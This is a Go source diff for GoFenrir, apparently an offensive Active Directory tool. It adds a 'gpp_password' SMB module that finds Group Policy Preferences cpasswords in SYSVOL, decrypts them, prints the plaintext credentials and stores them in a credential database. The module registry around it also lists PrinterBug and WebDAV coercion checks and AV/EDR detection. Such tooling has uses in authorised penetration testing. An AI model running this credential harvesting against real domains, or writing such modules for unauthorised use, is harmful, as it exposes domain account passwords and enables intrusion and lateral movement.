@@ -7,7 +7,9 @@ import (
 	"time"
 
 	"github.com/0xbbuddha/GoFenrir/core"
+	"github.com/0xbbuddha/GoFenrir/core/db"
 	smbcoerce "github.com/0xbbuddha/GoFenrir/modules/smb/coerce"
+	smbcreds "github.com/0xbbuddha/GoFenrir/modules/smb/credentials"
 	smbenum "github.com/0xbbuddha/GoFenrir/modules/smb/enumeration"
 	"github.com/0xbbuddha/GoFenrir/modules/sntp"
 	"github.com/0xbbuddha/GoFenrir/protocols/smb"
@@ -28,6 +30,7 @@ var smbModuleRegistry = []smbModule{
 	{"spooler", "Check whether the Print Spooler is reachable (PrinterBug coercion target)", modSpooler},
 	{"webdav", "Check whether the WebClient service is running (WebDAV coercion target)", modWebDAV},
 	{"enum_av", "Detect installed AV/EDR by matching services against known signatures", modEnumAV},
+	{"gpp_password", "Find GPP cpasswords in SYSVOL and decrypt them", modGPP},
 }
 
 func listSMBModules() {
@@ -100,6 +103,51 @@ func modSpooler(out *core.OutputBuffer, session *smb.Session, host string) {
 		out.Success("[spooler] Print Spooler is reachable (PrinterBug coercion likely possible)")
 	} else {
 		out.Failure("[spooler] Print Spooler not reachable (disabled or access denied)")
+	}
+}
+
+func modGPP(out *core.OutputBuffer, session *smb.Session, host string) {
+	cs, _ := core.ParseCredentials(smbUsername, smbPassword, smbHash, false)
+	if len(cs) == 0 {
+		out.Failure("[gpp_password] credentials required (-u with -p or -H)")
+		return
+	}
+	c := cs[0]
+	if smbKerberos && c.Password == "" && c.Hash == "" {
+		// GPP search uses a separate NTLM SMB client, not the Kerberos session.
+		out.Failure("[gpp_password] not supported with Kerberos (ccache); provide -p or -H")
+		return
+	}
+	entries, err := smbcreds.FindGPPPasswords(host, smbPort, smbDomain, c.Username, c.Password, c.Hash)
+	if err != nil {
+		out.Failure(fmt.Sprintf("[gpp_password] %s", core.FriendlyError(err)))
+		return
+	}
+	if len(entries) == 0 {
+		out.Section("GPP Passwords", 0)
+		out.TreeEntry("No cpassword found in SYSVOL", true)
+		return
+	}
+	out.Section("GPP Passwords", len(entries))
+	for i, e := range entries {
+		last := i == len(entries)-1
+		label := e.UserName
+		if label == "" {
+			label = e.RunAs
+		}
+		if label == "" {
+			label = "(unknown)"
+		}
+		out.TreeEntryColored(label, core.ColorRed, last)
+		if e.NewName != "" {
+			out.TreeDetail("NewName", e.NewName, false)
+		}
+		out.TreeDetail("CPassword", e.CPassword, false)
+		out.TreeDetail("Password", e.Password, false)
+		out.TreeDetail("File", e.FilePath, true)
+		if e.Password != "" && label != "(unknown)" {
+			db.AddCred(db.Cred{Domain: smbDomain, Username: label, Secret: e.Password, IsHash: false})
+		}
 	}
 }
 
